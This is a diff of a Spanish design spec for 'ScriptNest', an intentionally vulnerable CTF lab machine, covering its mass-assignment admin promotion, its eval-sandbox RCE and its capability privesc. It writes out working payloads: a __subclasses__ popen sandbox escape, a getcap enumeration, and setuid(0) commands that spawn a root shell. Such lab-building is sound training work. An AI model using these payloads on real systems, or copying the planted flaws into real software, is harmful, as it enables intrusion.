@@ -1,62 +1,98 @@
-# Máquina Vulnerable 3 — ShadowAdmin
+# Máquina Vulnerable 3 — ScriptNest
+
+> Reemplaza a la antigua "ShadowAdmin". Cambia el privesc de `sudo`+GTFOBins
+> (inviable bajo gVisor: el bit **setuid** no se honra, H-12) a **Linux
+> capabilities** (`cap_setuid+ep`), que gVisor **sí** honra (verificado, H-26).
+> Conserva el valor pedagógico de consultar **GTFOBins** (sección *Capabilities*).
 
 ## 1. Descripción general
 
-ShadowAdmin es la tercera máquina vulnerable del motor de laboratorios de DominioHackCTF, clasificada en dificultad **Medium**. Simula un panel administrativo interno con una funcionalidad operativa mal diseñada que permite inyección de comandos, y un sistema operativo subyacente con una regla de `sudo` mal configurada sobre un binario explotable (documentado en GTFOBins). A diferencia de VulneraWeb y FileLeak, que se centran en vulnerabilidades puramente de aplicación web, ShadowAdmin obliga al usuario a transicionar desde la capa de aplicación hacia la capa de sistema operativo, practicando la enumeración de privilegios sudo como técnica central de post-explotación.
+ScriptNest es la tercera máquina del motor de laboratorios de DominioHackCTF,
+dificultad **Medium–Hard**. Tercer stack distinto: **Python 3 + Flask** (máquina 1
+= PHP/Apache/MariaDB; máquina 2 = Node/Express/EJS). Simula un portal interno con
+registro/login, un fallo de **control de acceso** que permite auto-promoverse a
+administrador, un **ejecutor de scripts Python** en el panel admin vulnerable a
+**sandbox escape (RCE)**, y una **escalada de privilegios por capability** mal
+asignada a un binario.
 
-La máquina se distribuye como imagen Docker autocontenida, bajo el mismo modelo "llegar y levantar" del resto del motor de laboratorios.
+Imagen Docker autocontenida, modelo "llegar y levantar", bajo gVisor (`runsc`).
 
 ## 2. Objetivos de aprendizaje
 
-| Categoría | Concepto que se evalúa |
+| Categoría | Concepto |
 |---|---|
-| Compromiso de panel inicial | Explotación de una funcionalidad administrativa que ejecuta comandos del sistema a partir de input no sanitizado (command injection) |
-| Enumeración de privilegios | Uso de `sudo -l` para identificar binarios que el usuario comprometido puede ejecutar con privilegios elevados |
-| Escalación de privilegios (Misconfig / GTFOBins) | Abuso de un binario legítimo mal permisado en la configuración de `sudo` para obtener una shell root, siguiendo una técnica documentada en GTFOBins |
+| Broken Access Control | Mass-assignment / parameter tampering: el backend aplica campos no previstos del formulario → `is_admin = 0 → 1` |
+| RCE en Python | Escape de un "sandbox" de `eval` (no `os`/`subprocess` directos) vía la jerarquía de clases (`().__class__.__bases__[0].__subclasses__()`) |
+| Escalada de privilegios | Enumeración de capabilities (`getcap -r /`) y abuso de `cap_setuid+ep` sobre un binario, según GTFOBins |
 
 ## 3. Stack técnico
 
-- **Servidor web / panel:** aplicación web ligera (Python/Flask o Node.js, a definir según diversificación de stack respecto a las máquinas 1 y 2) que expone un panel administrativo con autenticación básica
-- **Sistema base:** Debian (imagen mínima)
-- **Aislamiento de ejecución:** contenedor Docker bajo gVisor (`runsc`)
-- **Persistencia:** sin persistencia entre reinicios, conforme al modelo de auto-expiración del motor
+- **Web:** Python 3 + Flask (servidor de desarrollo), sesiones con cookie firmada.
+- **Datos:** SQLite (archivo efímero en el contenedor; sin persistencia entre reinicios).
+- **Base:** `python:3.12-slim` (Debian). Servicio corre como usuario sin privilegios `web`.
+- **Aislamiento:** contenedor bajo gVisor (`runsc`), sin puertos publicados (se llega por VPN).
 
-## 4. Superficie de ataque y cadena de explotación
+## 4. Cadena de explotación
 
-ShadowAdmin expone un panel administrativo con credenciales obtenibles por fuerza bruta/diccionario simple o por una debilidad de autenticación menor (a definir en el detalle de implementación), seguido de una funcionalidad vulnerable a inyección de comandos, y culmina en una escalación de privilegios por configuración incorrecta de `sudo`.
+### 4.1 Acceso y escalada a administrador (Broken Access Control)
+- `POST /register` crea un usuario normal (`is_admin = 0`).
+- `POST /profile` actualiza el perfil **aplicando a ciegas los campos enviados** a la
+  fila del usuario. El formulario solo muestra `display_name`/`email`, pero el backend
+  no filtra: enviar `is_admin=1` (por curl/DevTools/Burp) promueve al usuario a admin.
+- Resultado: acceso al panel `/admin`.
 
-### 4.1 Punto de entrada 1 — Compromiso del panel inicial (Command Injection)
+### 4.2 RCE — Python sandbox escape
+- `/admin` expone un "ejecutor de scripts": evalúa una expresión Python con
+  `eval(code, {'__builtins__': {}})` y una **lista negra de subcadenas**:
+  `import`, `subprocess`, `eval`, `exec`, `compile`, `system`, `os.`,
+  `__builtins__`, `getattr`, `setattr`, `__mro__`, `lambda`, `breakpoint`.
+  Bloquea las vías directas y las variantes más comunes (incluida `['system']`
+  y la ofuscación con `getattr`/`__mro__`); **no** bloquea
+  `popen`/`__globals__`/`__bases__`/`__subclasses__` (el camino previsto).
+- No se puede usar `os`/`subprocess`/`system` directo, pero se escapa con la técnica clásica:
+  `[x.__init__.__globals__['popen']('id').read() for x in ().__class__.__bases__[0].__subclasses__() if x.__name__=='_wrap_close']`
+  → ejecuta comandos como el usuario `web` y devuelve la salida en la página.
+- Resultado: ejecución de comandos de bajo privilegio. **`user.txt`** legible aquí.
 
-- El panel administrativo incluye una herramienta operativa legítima (por ejemplo, un diagnóstico de red tipo "ping a un host" o una utilidad de "backup de logs") que construye un comando de shell concatenando directamente el input del usuario, sin sanitización ni uso de APIs seguras de ejecución (`subprocess` con lista de argumentos, `execFile`, etc.).
-- El campo de entrada (ej. `host` en la herramienta de ping) es inyectable mediante operadores de shell (`; whoami`, `&& id`, `` ` `` backticks) para ejecutar comandos arbitrarios en el contexto del proceso del servidor web.
-- Resultado esperado: ejecución de comandos arbitrarios como el usuario de servicio (no root), suficiente para obtener una shell interactiva de bajo privilegio.
-
-### 4.2 Punto de entrada 2 — Escalación de privilegios vía sudo mal configurado
-
-- Una vez con shell de bajo privilegio, la enumeración estándar de post-explotación revela, mediante `sudo -l`, que el usuario de servicio puede ejecutar un binario específico como root sin contraseña (`NOPASSWD`), sin que esa regla esté justificada por una necesidad operativa real — el antipatrón de misconfiguración central de la máquina.
-- El binario expuesto corresponde a uno de los casos documentados en GTFOBins (por ejemplo `find`, `vim`, `less`, `awk` o similar — a definir en el detalle de implementación) que permite, a través de su funcionalidad legítima, generar una shell con los privilegios heredados de `sudo`.
-- El usuario debe identificar el binario en GTFOBins, construir el payload correspondiente a esa técnica específica y ejecutar la escalación para obtener una shell root.
-- Resultado esperado: shell interactiva con privilegios root.
+### 4.3 Privesc — capability mal asignada
+- Enumeración: `getcap -r / 2>/dev/null` revela un binario de "mantenimiento" con
+  `cap_setuid+ep` (p. ej. una copia de Python en `/usr/local/bin/`).
+- Explotación (GTFOBins → *Capabilities*): el binario hace `os.setuid(0)` y lanza una
+  shell/lee el archivo → **root**.
+- Resultado: **`root.txt`**.
 
 ## 5. Flags
 
-| Flag | Punto de obtención | Nivel de acceso demostrado |
+| Flag | Dónde | Cómo |
 |---|---|---|
-| `user.txt` | Tras explotar el command injection en la herramienta del panel y obtener shell como usuario de servicio | Ejecución de comandos de aplicación / acceso de bajo privilegio |
-| `root.txt` | Tras explotar la regla de sudo mal configurada sobre el binario vulnerable | Control total del sistema (root) |
+| `user.txt` | home de `web` | tras el RCE (sandbox escape) |
+| `root.txt` | `/root` (600) | tras el privesc por capability |
 
-## 6. Flujo de resolución esperado (resumen)
+## 6. Decisiones de implementación (cerradas)
+- Nombre/slug: **ScriptNest** / `scriptnest`, imagen `scriptnest:latest`, puerto interno 5000.
+- Privesc por **capability** (no sudo): justificado por H-12 (setuid) + H-26 (caps sí funcionan).
+- El Flask corre como `web` **sin** capabilities; la cap vive en un binario separado.
+- Credenciales: no hay admin por defecto; el usuario se auto-promueve (el fallo es el punto).
 
-1. Reconocimiento del servicio web y acceso al panel administrativo (autenticación débil o credenciales por defecto).
-2. Identificación de la herramienta operativa vulnerable a command injection dentro del panel.
-3. Explotación del command injection → shell de bajo privilegio (`user.txt` disponible en este punto).
-4. Enumeración de privilegios con `sudo -l` → identificación del binario mal configurado.
-5. Búsqueda de la técnica correspondiente en GTFOBins y ejecución del payload de escalación.
-6. Obtención de shell root (`root.txt`).
+## 7. Estado de construcción
+- [x] Spec (este archivo)
+- [x] Base: app Flask (auth + mass-assignment + panel admin + ejecutor), Dockerfile, compose, entrypoint
+- [x] Filtro del sandbox + payload documentado (escape por `__subclasses__` → `popen`)
+- [x] Binario con `cap_setuid` (`/usr/local/bin/sn-maint`) + flags + privesc
+- [x] **Prueba e2e completa bajo gVisor (04-dic): cadena 4/4 verificada por curl**
+      - mass-assignment `is_admin=1` → `/admin` 200
+      - RCE sandbox escape → `uid=1000(web)`
+      - `getcap -r /` → `/usr/local/bin/sn-maint cap_setuid=ep`
+      - privesc → `root.txt`; user.txt legible por `web`
+- [x] README (`README.md`) + writeups ES/EN (`docs/writeups/ScriptNest/`) + ficha (`contenido/maquinas/scriptnest.md`)
+- [x] Filtro del sandbox endurecido (06-dic): bloquea `system`/`os.`/`getattr`/`__mro__`/`lambda`/… sin romper el payload previsto (verificado por rebuild + curl)
+- [x] registrado en dev (06-dic): imagen `scriptnest:latest` construida + alta en la BD dev (máquina + flags hasheadas) + verificado. **No** va en el seed (catálogo no pre-asignado; se agrega por el panel, como FileLeak). Alta en **prod** pendiente por el panel admin
 
-## 7. Consideraciones de diseño
-
-- El acceso inicial al panel administrativo no debe depender de una vulnerabilidad de autenticación compleja (SQLi, bypass avanzado), ya que esa categoría ya fue cubierta en VulneraWeb; se opta por una debilidad de autenticación simple (credenciales débiles/por defecto) para mantener el foco pedagógico de esta máquina en command injection y privesc por sudo.
-- El binario elegido para la regla de `sudo` debe ser uno con una entrada clara y vigente en GTFOBins, evitando binarios cuya técnica de explotación dependa de versiones muy específicas que puedan no estar disponibles en la imagen base Debian elegida.
-- A diferencia de VulneraWeb (privesc vía funcionalidad administrativa ad-hoc) y de la futura máquina de RCE en Flask, ShadowAdmin aísla la escalación de privilegios como objetivo de aprendizaje explícito y autocontenido, apoyándose en una herramienta externa real (GTFOBins) que el usuario deberá consultar, acercando la experiencia del laboratorio a una metodología de explotación real.
-- Queda pendiente de definición en la fase de implementación: el mecanismo exacto de autenticación débil del panel, el stack definitivo (Flask vs Node.js) y el binario GTFOBins específico a utilizar.
+## 8. Payloads de referencia (para el writeup)
+- **A admin:** en `POST /profile`, agregar el campo `is_admin=1` (curl/DevTools/Burp).
+- **RCE (ejecutor `/admin`):**
+  `[x.__init__.__globals__['popen']('id').read() for x in ().__class__.__bases__[0].__subclasses__() if x.__name__=='_wrap_close']`
+- **Enumeración:** vía el RCE, `getcap -r / 2>/dev/null` → `/usr/local/bin/sn-maint cap_setuid=ep`.
+- **Privesc (GTFOBins capabilities, python):**
+  `sn-maint -c 'import os; os.setuid(0); os.system("/bin/bash")'` (shell root) o
+  `sn-maint -c 'import os; os.setuid(0); print(open("/root/root.txt").read())'`.
